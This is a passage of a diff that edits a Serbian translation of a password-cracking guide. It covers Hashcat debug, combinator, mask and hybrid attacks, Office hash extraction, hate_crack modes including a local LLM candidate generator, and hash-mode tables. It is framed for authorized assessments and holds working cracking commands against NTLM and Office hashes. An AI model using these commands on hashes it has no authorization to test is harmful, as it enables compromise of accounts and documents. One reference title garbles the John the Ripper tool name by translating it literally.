-Hashcat debug režim beleži transformacije pravila odvojeno od uobičajenog izlaza o statusu i rezultatima. Režim `4` zapisuje `baseword:rule:candidate`; režim `5` dodaje izvornu listu reči. Uvek eksplicitno postavite `--debug-file`. U suprotnom, Hashcat otvara `hashcat.debugfile` u svom direktorijumu profila, a preusmeravanje stdout-a hvata izlaz konzole, a ne ove zapise. Debug datoteke se otvaraju u režimu dodavanja, zato uklonite ili rotirajte staru datoteku pre novog merenja i zaštitite je jer sadrži baseword-e i kandidate u otvorenom tekstu.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+Hashcat režim za otklanjanje grešaka beleži transformacije pravila odvojeno od uobičajenog izlaza o statusu i rezultatima. Režim `4` upisuje `baseword:rule:candidate`; režim `5` dodaje izvornu listu reči. Uvek izričito navedite `--debug-file`. U suprotnom, Hashcat otvara `hashcat.debugfile` u direktorijumu svog profila, a preusmeravanje stdout-a hvata tok konzole, a ne ove zapise. Datoteke za otklanjanje grešaka otvaraju se u režimu dodavanja, zato uklonite ili rotirajte staru datoteku pre novog merenja i zaštitite je jer sadrži osnovne reči i kandidate u čistom tekstu.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 rm -f debug.txt
@@ -835,12 +835,12 @@ hashcat-rosetta debug.txt --wordlists --detail
 hashcat-rosetta debug.txt --export report.json --format json
 ```
 
-Koristite `frequency` da biste pronašli pravila koja se najčešće primenjuju, `basewords` da biste izmerili pokrivenost različitih ulaznih reči, a `candidates` da biste prebrojali različite izlaze. Rangiranje kandidata obično je najbolja polazna tačka za skraćivanje liste, jer često primenjeno pravilo i dalje može da pretvori mnogo ulaznih reči u iste kandidate. Kopirajte pravila najveće vrednosti u manju datoteku, ponovo je pokrenite nad preostalim hash vrednostima i uporedite izveštaje između pokretanja. Režim `5` takođe pokazuje da li svaka izvorna wordlist datoteka doprinosi korisnim osnovnim rečima; forsirajte parsiranje pomoću `--debug-mode 4` ili `--debug-mode 5` kada dvotačke u podacima otežavaju automatsko prepoznavanje.<sup>[[6]](#references)[[9]](#references)</sup>
+Koristite `frequency` da pronađete pravila koja se najčešće primenjuju, `basewords` da izmerite obuhvat različitih ulaza, a `candidates` da prebrojite različite izlaze. Rangiranje kandidata je obično najbolja polazna tačka za smanjivanje skupa, jer često primenjivano pravilo i dalje može da svede više ulaza na iste kandidate. Kopirajte pravila najveće vrednosti u manju datoteku, ponovo je pokrenite nad preostalim heševima i uporedite izveštaje iz različitih pokretanja. Režim `5` pokazuje i da li svaka izvorna lista reči doprinosi korisnim osnovnim rečima; forsirajte parsiranje pomoću `--debug-mode 4` ili `--debug-mode 5` kada dvotačke u podacima čine automatsko prepoznavanje dvosmislenim.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- **Wordlist combinator** napad
+- Napad kombinovanjem **lista reči**
 
-Moguće je **kombinovati 2 wordlist datoteke u 1** pomoću hashcat-a.\
-Ako je lista 1 sadržala reč **„hello“**, a druga 2 reda sa rečima **„world“** i **„earth“**, generisaće se reči `helloworld` i `helloearth`.
+Hashcat može da **kombinuje 2 liste reči u 1** .\
+Ako je na prvoj listi bila reč **„hello“** , a druga je sadržala 2 reda s rečima **„world“** i **„earth“**. Biće generisane reči `helloworld` i `helloearth`.
 
 ```bash
 # This will combine 2 wordlists
@@ -853,20 +853,20 @@ hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt
 hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt -j $- -k $!
 ```
 
-#### Napadi kombinatorom vođeni gramatikom (primer šifrovanog Office dokumenta)
+#### <span class="translation-source-anchor" id="grammar-driven-combinator-attacks-encrypted-office-example"></span>Napadi kombinovanjem zasnovani na gramatici (primer šifrovane Office datoteke)
 
-Lozinka može biti duga i sadržati više klasa znakova, a ipak imati mali **efektivni prostor pretrage** ako prati poznatu gramatiku. Za šifrovani Office dokument dobijen tokom ovlašćene procene, `office2john.py` izdvaja zapis za proveru lozinke; to omogućava lokalno pogađanje bez blokiranja, ograničavanja brzine ili MFA provera na mreži. Time se ne zaobilazi šifrovanje dokumenta.<sup>[[2]](#references)[[5]](#references)</sup>
+Lozinka može biti duga i sadržati nekoliko klasa znakova, a ipak imati mali **efektivni prostor pretrage** ako prati poznatu gramatiku. Za šifrovani Office dokument pribavljen tokom ovlašćene procene, `office2john.py` izdvaja zapis za proveru lozinke; to omogućava lokalno pogađanje bez blokada, ograničenja broja pokušaja ili MFA. Time se ne zaobilazi šifrovanje dokumenta.<sup>[[2]](#references)[[5]](#references)</sup>
 
-Uklonite polje sa nazivom datoteke koje John dodaje ispred, tako da Hashcat dobije samo verifikator:<sup>[[2]](#references)</sup>
+Uklonite polje s nazivom datoteke koje John dodaje na početak, kako bi Hashcat dobio samo zapis za proveru:<sup>[[2]](#references)</sup>
 
 ```bash
 python3 /path/to/office2john.py secrets.xlsx | sed 's/^[^:]*://' > office.hash
 head -c 40 office.hash; echo
 ```
 
-Izaberite `-m` na osnovu izdvojenog prefiksa, a ne ekstenzije datoteke. Hashcat mapira `$office$*2007*`, `$office$*2010*` i `$office$*2013*` u režime `9400`, `9500` i `9600`; zastareli zapisi `$oldoffice$0/$1` i `$oldoffice$3/$4` koriste režime `9700` i `9800`.<sup>[[3]](#references)</sup>
+Izaberite `-m` iz izdvojenog prefiksa, a ne iz ekstenzije datoteke. Hashcat mapira `$office$*2007*`, `$office$*2010*` i `$office$*2013*` na režime `9400`, `9500` i `9600`; zapisima starog formata `$oldoffice$0/$1` i `$oldoffice$3/$4` odgovaraju režimi `9700` i `9800`, tim redom.<sup>[[3]](#references)</sup>
 
-Ako informacije o ponovnoj upotrebi lozinki, pravilima, nagoveštajima ili osobama koje poznaju korisnika otkriju gramatiku kao što je `<word><number><optional !><word>`, pripremite nezavisno nabrojivi prefiks kao levi rečnik. Ovaj primer testira brojeve od `0` do `99`; opseg i transformacije prilagodite dokazima prikupljenim tokom procene.<sup>[[5]](#references)</sup>
+Ako informacije o ponovnoj upotrebi lozinki, pravilima, nagoveštajima ili osobama koje poznaju korisnika otkriju gramatiku kao što je `<word><number><optional !><word>`, materijalizujte nezavisno nabrojivi prefiks kao levi rečnik. Ovaj primer testira brojeve od `0` do `99`; zamenite opseg i transformacije dokazima iz procene.<sup>[[5]](#references)</sup>
 
 ```bash
 while IFS= read -r word; do
@@ -876,15 +876,15 @@ while IFS= read -r word; do
 done < words.txt > wordsAndNumbers.txt
 ```
 
-Hashcat attack mode `1` dodaje svaki red desnog rečnika na kraj svakog reda levog rečnika, tako da datoteke sa `L` i `R` redova daju `L × R` kandidata pre primene bilo kakvih pravila. Sledeća komanda je namenjena posebno za legacy `$oldoffice$3/$4` zapis; promenite mode za druge Office formate.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+Režim napada Hashcata `1` dodaje svaki red desnog rečnika svakom redu levog rečnika, pa datoteke sa `L` i `R` redova daju `L × R` kandidata pre primene bilo kojih pravila. Sledeća komanda namenjena je isključivo zapisu starog formata `$oldoffice$3/$4`; promenite režim za druge Office formate.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 ```bash
 hashcat -m 9800 -a 1 office.hash wordsAndNumbers.txt english-88k-upper.txt
 ```
 
-Ovaj obrazac pretprocesiranja može se primeniti i na druge formate koji se mogu proveriti offline: generišite samo verovatne varijante velikih i malih slova, datuma, separatora, cifara ili interpunkcije za jednu komponentu, pa je zatim kombinujte sa preostalom komponentom umesto da brute-force-ujete nominalnu punu dužinu.<sup>[[4]](#references)[[5]](#references)</sup>
+Ovaj obrazac predobrade može se primeniti i na druge formate koji se mogu proveriti van mreže: nabrojite samo verovatne varijante velikih i malih slova, datume, razdvajače, cifre ili interpunkciju za jednu komponentu, a zatim je spojite sa preostalom komponentom umesto da isprobavate sve kombinacije nominalne pune dužine.<sup>[[4]](#references)[[5]](#references)</sup>
 
-- **Mask attack** (`-a 3`)
+- **Napad maskom** (`-a 3`)
 
 ```bash
 # Mask attack with simple mask
@@ -918,17 +918,17 @@ hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt -1 ?d?s ?u?l?l?l?l?l?l?l?1
 hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt .\masks.hcmask
 ```
 
-#### Proverite `.hcmask` datoteke pre pokretanja
+#### <span class="translation-source-anchor" id="validate-hcmask-files-before-a-run"></span>Proverite datoteke `.hcmask` pre pokretanja
 
-Neispravan red može da se provuče među ispravnim maskama, zato pre pokretanja napada proverite celu datoteku i procenjeni prostor ključeva. HashcatRosetta prijavljuje red koji sadrži grešku i vraća status različit od nule ako je bilo koja maska neispravna, pa je ova provera pogodna za skripte ili CI.<sup>[[6]](#references)[[9]](#references)</sup>
+Neispravan red može da se izgubi među ispravnim maskama, zato proverite celu datoteku i procenjeni prostor ključeva pre pokretanja napada. HashcatRosetta prijavljuje red koji izaziva grešku i vraća status različit od nule ako je bilo koja maska neispravna, što ovu proveru čini pogodnom za skripte ili CI.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 hashcat-rosetta masks.hcmask --verify-masks
 ```
 
-Nemojte normalizovati mask fajlove pomoću generičkih CSV ili tekstualnih parsera. Hashcat podržava prilagođene skupove znakova `?1` do `?8`, tretira `#` kao komentar samo kada je prvi bajt i uklanja escape sekvence sa obrnutom kosom crtom u jednom prolazu, pre tumačenja tokena `?`. Zato se razmaci pre `#` tretiraju kao podaci maske, a escaping može promeniti da li je niz literal ili token skupa znakova.<sup>[[6]](#references)[[9]](#references)</sup>
+Nemojte normalizovati datoteke maski pomoću generičkih CSV ili tekstualnih parsera. Hashcat podržava prilagođene skupove znakova od `?1` do `?8`, tretira `#` kao komentar samo kada je prvi bajt i uklanja escape sekvence sa obrnutom kosom crtom u jednom prolazu, pre tumačenja tokena `?`. Zato su početni razmaci pre `#` deo maske, a escape sekvence mogu da promene da li je niz doslovni znak ili token skupa znakova.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- Napad Wordlist + Mask (`-a 6`) / Mask + Wordlist (`-a 7`)
+- Napad Rečnik + maska (`-a 6`) / Maska + rečnik (`-a 7`)
 
 ```bash
 # Mask numbers will be appended to each word in the wordlist
@@ -938,9 +938,9 @@ hashcat.exe -a 6 -m 1000 C:\Temp\ntlm.txt \wordlist.txt ?d?d?d?d
 hashcat.exe -a 7 -m 1000 C:\Temp\ntlm.txt ?d?d?d?d \wordlist.txt
 ```
 
-#### Hashcat napadi prilagođeni cilju uz hate_crack
+#### <span class="translation-source-anchor" id="target-trained-hashcat-passes-with-hate_crack"></span>Hashcat prolazi prilagođeni cilju uz hate_crack
 
-[hate_crack](https://github.com/trustedsec/hate_crack) orkestrira lokalne Hashcat sesije nakon što imate datoteku sa hash-evima i znate Hashcat režim. Hashcat mora biti zasebno instaliran. Klonirajte repozitorijum sa podmodulima, pokrenite `make`, a zatim započnite interaktivnu sesiju; primer režima `1000` odnosi se na NTLM, a ne na univerzalnu podrazumevanu vrednost. U postojećim klonovima pre korišćenja opcija PCFG i PRINCE-LING pokrenite `git submodule update --init --recursive`.<sup>[[13]](#references)[[14]](#references)</sup>
+[hate_crack](https://github.com/trustedsec/hate_crack) orkestrira lokalne Hashcat prolaze kada već imate datoteku sa hešom i znate njegov Hashcat režim. Hashcat se mora zasebno instalirati. Klonirajte repozitorijum zajedno sa podmodulima, pokrenite `make`, pa započnite interaktivnu sesiju; primer režima `1000` odnosi se na NTLM i nije univerzalna podrazumevana vrednost. Postojeći klonovi zahtevaju `git submodule update --init --recursive` pre korišćenja opcija PCFG i PRINCE-LING.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 git clone --recurse-submodules https://github.com/trustedsec/hate_crack.git
@@ -949,7 +949,7 @@ make
 hate_crack hashes.txt 1000
 ```
 
-**Naučite gramatiku iz oporavljenih otvorenih tekstova.** Pokrenite početni prolaz kroz rečnik i pravila, a zatim obučite `pcfg_cracker` pomoću otvorenih tekstova relevantnih za cilj. Podesite `pcfgRuleset` u `config.json` na obučeni skup pravila i izaberite PCFG (meni `20`) da biste verovatne strukture prosleđivali u Hashcat ili PRINCE-LING (`21`) da biste napravili PRINCE početnu listu vođenu gramatikom. Ograničite broj kandidata koje generišu ova dva alata pomoću `pcfgMaxCandidates` i `pcfgPrinceLingMaxCandidates`; hate_crack ne obučava gramatiku umesto vas. PCFG uči verovatnoću struktura kao što su osnovna reč praćena ciframa i simbolima, za razliku od fiksne gramatike u [primeru napada kombinatorom](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
+**Naučite gramatiku iz oporavljenih otvorenih tekstova.** Pokrenite početni prolaz kroz rečnik i pravila, a zatim obučite `pcfg_cracker` na otvorenim tekstovima relevantnim za cilj. Podesite `pcfgRuleset` u `config.json` na obučeni skup pravila i izaberite PCFG (opcija menija `20`) da biste prosleđivali verovatne strukture u Hashcat, ili PRINCE-LING (`21`) da biste napravili osnovnu listu PRINCE-a vođenu gramatikom. Ograničite oba generatora pomoću `pcfgMaxCandidates` i `pcfgPrinceLingMaxCandidates`; hate_crack ne obučava gramatiku umesto vas. PCFG uči verovatnoću struktura kao što su osnovna reč praćena ciframa i simbolima, za razliku od fiksne gramatike u [primeru kombinatora](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 cd pcfg_cracker
@@ -959,17 +959,17 @@ cd ..
 hate_crack hashes.txt 1000
 ```
 
-**Izvedi pravila unazad na osnovu poznatih lozinki.** Spoonman (meni `22`) uzima korpus u čistom tekstu, uključujući nepraznu `.out` datoteku trenutne sesije, i izvodi mala slova kao basewords, zajedno sa Hashcat pravilima koja rekonstruišu uočene lozinke. Rangira pravila prema broju lozinki iz korpusa koje reprodukuju. Počni od nivoa koji pokriva 50% lozinki i proširi ga samo ako je opravdano povećanje keyspace-a; kombinuj izvedene basewords sa drugim relevantnim listama reči kada pokrivenost ograničava nedostajuće stablo reči, a ne mutacija. Hashcat prihvata najviše 31 funkciju po pravilu, a njegova abeceda pozicija obuhvata samo indekse `0`–`35`; Spoonman koristi doslovni baseword i no-op pravilo kada lozinka ne može da se kodira. Veoma veliki korpusi mogu dostići ograničenje brojača zbog ograničene memorije, zato proveri prijavljenu pokrivenost umesto da pretpostaviš potpunu rekonstrukciju. Pre samostalnog ponovnog korišćenja izlaza pogledaj [ponašanje Hashcat pravila](#explain-and-profile-rule-files).<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**Pravila izvodi unazad iz poznatih lozinki.** Spoonman (meni `22`) uzima korpus običnog teksta, uključujući nepraznu datoteku `.out` tekuće sesije, i izvodi osnovne reči sastavljene od malih slova, zajedno s Hashcat pravilima koja rekonstruišu uočene lozinke. Pravila rangira prema broju lozinki iz korpusa koje reprodukuju. Počnite od nivoa koji pokriva 50% najčešćih lozinki i proširujte ga samo ako je dodatni prostor ključeva opravdan; izvedene osnovne reči kombinujte s drugim relevantnim listama reči kada pokrivenost ograničava nedostajuća osnova, a ne mutacija. Hashcat prihvata najviše 31 funkciju po pravilu, a njegov alfabet pozicija obuhvata samo indekse `0`–`35`; Spoonman koristi doslovnu osnovnu reč i pravilo bez operacija kada lozinka ne može da se kodira. Veoma veliki korpusi mogu dostići ograničenje brojača s ograničenom memorijom, zato se oslonite na prikazani procenat pokrivenosti, umesto da pretpostavite potpunu rekonstrukciju. Pre samostalne ponovne upotrebe izlaznih podataka pogledajte [ponašanje Hashcat pravila](#explain-and-profile-rule-files).<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Izaberi generator prema dostupnim dokazima.** OMEN (`13`) obučava model prelaza između znakova na osnovu liste lozinki i generiše kandidate po redosledu verovatnoće, uz ograničenje `omenMaxCandidates`. Markov brute force (`15`) može umesto toga da napravi `.hcstat2` tabelu iz trenutnih provaljenih lozinki u `.out` datoteci ili iz izabrane liste i da testira inkrementalni raspon dužina. Kada su informacije o meti u obliku proze, a ne lozinki, N-gram (`16`) prosleđuje korpus, uključujući gzip ulaz, programu `ngramX.bin`; podrazumevana veličina grupe je tri. Ovo su alternative, a ne tri kopije iste liste kandidata.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
+**Izaberite generator prema dostupnim dokazima.** OMEN (`13`) obučava model prelaza znakova na osnovu liste lozinki i generiše kandidate redom po verovatnoći, do ograničenja `omenMaxCandidates`. Markovljeva gruba sila (`15`) umesto toga može da napravi tabelu `.hcstat2` iz trenutno razbijenih lozinki u `.out` ili iz izabrane liste i da ispituje inkrementalni raspon dužina. Kada su informacije o cilju u prozi, a ne u lozinkama, N-gram (`16`) prosleđuje korpus, uključujući gzip ulaz, programu `ngramX.bin`; podrazumevana veličina grupe je tri. Ovo su alternative, a ne tri kopije iste liste kandidata.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Proširuj samo male, verovatne skupove.** Permutation (`17`) menja redosled svih znakova u svakoj ulaznoj reči, pa i jedna reč od osam znakova daje `8!` permutacija. Combipow (`19`) generiše neprazne kombinacije podskupova iz kratkog skupa reči za passphrase; `-s` umeće razmake, a alat odbija više od 63 ulazna reda. Combinator (`6`) može da spaja više lista reči pomoću separatora preko `--sepFill`; obično spajanje dveju lista pokriveno je gore opisanim [nativnim Hashcat combinator-om](#hashcat-attacks).<sup>[[13]](#references)[[14]](#references)</sup>
+**Proširujte samo male i verovatne skupove.** Permutation (`17`) menja redosled svih znakova u svakoj ulaznoj reči, pa čak i jedna reč od osam znakova daje `8!` permutacija. Combipow (`19`) emituje neprazne kombinacije podskupova iz malog skupa reči za pristupну frazu; `-s` umeće razmake, a alat odbija više od 63 ulazna reda. Combinator (`6`) može da spoji više lista reči s razdvajačima pomoću opcije `--sepFill`; obično nadovezivanje dve liste obavlja gore opisani [izvorni Hashcat combinator](#hashcat-attacks).<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Odredi budžet za napade sa povratnom spregom.** Fingerprint (`5`) iterativno proširuje novootkrivene lozinke, koristeći sve veću dužinu fragmenata, umesto da u svakoj rundi ponovo obrađuje ceo korpus; prag keyspace-a za kombinacije preskače preveliki prolaz `-a 1`. Hybrid (`7`) prvo isprobava jeftinije dodatke `?s?d`, pa zatim šire maske za dodavanje prefiksa ili sufiksa `?a`; trajanje izvršavanja ograničava `hcatHybridMaxRuntime`. Ovo je važno zato što je cena hibridnog prolaza jednaka veličini liste reči pomnoženoj prostorom maske, pa široka maska nad velikom listom može daleko premašiti početne prolaze.<sup>[[13]](#references)[[14]](#references)</sup>
+**Napade prilagodite povratnim informacijama i budžetu.** Fingerprint (`5`) iterativno proširuje novootkrivene lozinke koristeći sve duže fragmente, umesto da u svakom krugu ponovo proširuje čitav korpus; prag prostora kombinacija preskače prevelik prolaz `-a 1`. Hybrid (`7`) prvo isprobava jeftinije dodatke `?s?d`, a zatim šire maske za dodavanje prefiksa/sufiksa `?a`, dok `hcatHybridMaxRuntime` ograničava trajanje izvršavanja. Ovo je važno zato što je cena hibridnog prolaza jednaka veličini liste reči pomnoženoj prostorom maske, pa široka maska nad velikom listom može višestruko premašiti početne prolaze.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Generiši kandidate iz oporavljenih lozinki pomoću lokalnog LLM-a.** Nakon početnog prolaza koji je napravio nepraznu datoteku `<hashfile>.out`, hate_crack-ov LLM napad (glavni meni `12`, podmeni **Cracked passwords** `3`) može da zaključi koje su basewords, godine, sufiksi i velika i mala slova karakteristični za metu, pa zatim da prosledi nove kandidate Hashcat-u. Manji korpusi mogu da uključe oporavljene čitljive lozinke u upit modelu; veći korpusi se umesto toga sažimaju u statistiku. Ovaj pristup uopštava uočene obrasce, umesto da samo ponavlja fiksna [pravila](#explain-and-profile-rule-files) ili [maske](#hashcat-attacks) navedene iznad.<sup>[[13]](#references)[[14]](#references)</sup>
+**Generišite kandidate iz oporavljenih lozinki pomoću lokalnog LLM-a.** Nakon što početni prolaz proizvede neprazan `<hashfile>.out`, LLM napad u hate_crack-u (glavni meni `12`, podmeni **Razbijene lozinke** `3`) može da zaključi osnovne reči, godine, sufikse i način pisanja velikih i malih slova specifične za cilj, a zatim da prosledi nove kandidate programu Hashcat. Kod malih korpusa, oporavljeni tekstovi mogu se uključiti u upit modelu; veći korpusi se umesto toga sažimaju u statistiku. Tako se uopštavaju uočene konvencije, umesto da se samo ponavljaju fiksna [pravila](#explain-and-profile-rule-files) ili [maske](#hashcat-attacks) iznad.<sup>[[13]](#references)[[14]](#references)</sup>
 
-Podesi već pokrenuti lokalni Ollama model u hate_crack-ovoj `.env` datoteci; model se ne preuzima automatski. `OLLAMA_NO_CLOUD=true` odbija modele označene kao cloud i adrese eksternih endpoint-a. Sam endpoint na localhost-u nije dovoljan: Ollama može udaljeno da posreduje za `-cloud` model, a upiti mogu da sadrže oporavljene čitljive lozinke ili statistiku korpusa. Ovo podešavanje i dalje dozvoljava endpoint-e na privatnoj mreži i ne može da isključi posrednički proxy za prenos, zato proveri putanju zaključivanja pre slanja podataka klijenta.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
+Konfigurišite već dostupni lokalni Ollama model u datoteci `.env` programa hate_crack; model se ne preuzima automatski. Opcija `OLLAMA_NO_CLOUD=true` odbija modele označene kao cloud i adrese udaljenih krajnjih tačaka. Sama krajnja tačka na localhost-u nije dovoljna: Ollama može udaljeno da prosleđuje zahteve modelu `-cloud`, a upiti mogu da sadrže oporavljene tekstove ili statistiku korpusa. Ova postavka i dalje dozvoljava krajnje tačke u privatnim mrežama i ne može da isključi posrednički transportni server, zato proverite putanju zaključivanja pre slanja podataka klijenta.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
 
 ```dotenv
 LLM_BACKEND=ollama
@@ -983,15 +983,15 @@ hate_crack hashes.txt 1000
 # Select 12 (LLM Attack), then 3 (Cracked passwords).
 ```
 
-Uporedite prinos kandidata sa jeftinijim prolazima pomoću pravila, maski i modela obučenog na ciljnom skupu pre nego što izdvojite veći budžet. Model generiše pogađanja; Hashcat ih i dalje proverava u odnosu na hash vrednosti.<sup>[[13]](#references)[[14]](#references)</sup>
+Uporedite broj dobijenih kandidata s jeftinijim prolazima zasnovanim na pravilima, maskama i podacima o cilju pre nego što izdvojite veći budžet. Model generiše pokušaje; Hashcat ih i dalje proverava u odnosu na heševe.<sup>[[13]](#references)[[14]](#references)</sup>
 
-#### Hashcat režimi
+#### <span class="translation-source-anchor" id="hashcat-modes"></span>Hashcat režimi
 
 ```bash
 hashcat --example-hashes | grep -B1 -A2 "NTLM"
 ```
 
-Cracking Linux Hashes - /etc/shadow fajl
+Probijanje Linux heševa – datoteka /etc/shadow
 
 ```
  500 | md5crypt $1$, MD5(Unix)                          | Operating-Systems
@@ -1000,14 +1000,14 @@ Cracking Linux Hashes - /etc/shadow fajl
 1800 | sha512crypt $6$, SHA512(Unix)                    | Operating-Systems
 ```
 
-Crackovanje Windows hash-eva
+Probijanje Windows heševa
 
 ```
 3000 | LM                                               | Operating-Systems
 1000 | NTLM                                             | Operating-Systems
 ```
 
-Razbijanje uobičajenih hash-eva aplikacija
+Probijanje heševa u uobičajenim aplikacijama
 
 ```
   900 | MD4                                              | Raw Hash
@@ -1021,23 +1021,23 @@ Razbijanje uobičajenih hash-eva aplikacija
 
 
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Unutar GoBruteforcer-a: podrazumevane postavke servera generisane pomoću AI, slabe lozinke i kampanje usmerene na kriptovalute](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
-- [2] [John the Ripper: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
-- [3] [Primeri hash vrednosti za Hashcat i režimi za Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [4] [combinator attack u Hashcat-u](https://hashcat.net/wiki/doku.php?id=combinator_attack)
-- [5] [Planiranje nasleđivanja akreditiva](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
+- [1] [Unutar GoBruteforcer-a: podrazumevana podešavanja servera generisana veštačkom inteligencijom, slabe lozinke i kampanje usmerene na kriptovalute](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
+- [2] [Džon Trbosjek: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
+- [3] [Primeri heševa za Hashcat i režimi za Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [4] [Kombinatorni napad u Hashcat-u](https://hashcat.net/wiki/doku.php?id=combinator_attack)
+- [5] [Planiranje upravljanja akreditivima](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
 - [6] [Repozitorijum HashcatRosetta](https://github.com/bandrel/HashcatRosetta)
-- [7] [Implementacija debug fajla u Hashcat-u](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
+- [7] [Implementacija datoteke za otklanjanje grešaka u Hashcat-u](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
 - [8] [Pomoć za komandnu liniju Hashcat-a](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
-- [9] [HashcatRosetta: Čitanje kamena iz Rozete za razbijanje lozinki](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
-- [10] [Repozitorijum i upotreba PCFG Cracker-a](https://github.com/lakiw/pcfg_cracker)
-- [11] [Repozitorijum i korisničko uputstvo za OMEN](https://github.com/RUB-SysSec/OMEN)
-- [12] [Originalni issue i dizajn izvođenja pravila za Spoonman](https://github.com/trustedsec/hate_crack/issues/169)
-- [13] [Repozitorijum hate_crack i dokumentacija napada](https://github.com/trustedsec/hate_crack)
-- [14] [Šta je novo u hate_crack od verzije 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
-- [15] [Politika odredišta LLM-a u hate_crack-u](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
+- [9] [HashcatRosetta: čitanje Rozetskog kamena razbijanja lozinki](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
+- [10] [Repozitorijum PCFG Cracker-a i njegovo korišćenje](https://github.com/lakiw/pcfg_cracker)
+- [11] [Repozitorijum OMEN-a i korisnički vodič](https://github.com/RUB-SysSec/OMEN)
+- [12] [Prvobitni problem projekta Spoonman i dizajn izvođenja pravila](https://github.com/trustedsec/hate_crack/issues/169)
+- [13] [Repozitorijum hate_crack i dokumentacija o napadima](https://github.com/trustedsec/hate_crack)
+- [14] [Šta je novo u hate_crack-u od verzije 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
+- [15] [Pravila za odredišta LLM-a u hate_crack-u](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Upotreba bkcrack-a](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [bkcrack: uputstvo za known-plaintext](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [Vodič za napad poznatim otvorenim tekstom pomoću bkcrack-a](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
 {{#include ../banners/hacktricks-training.md}}
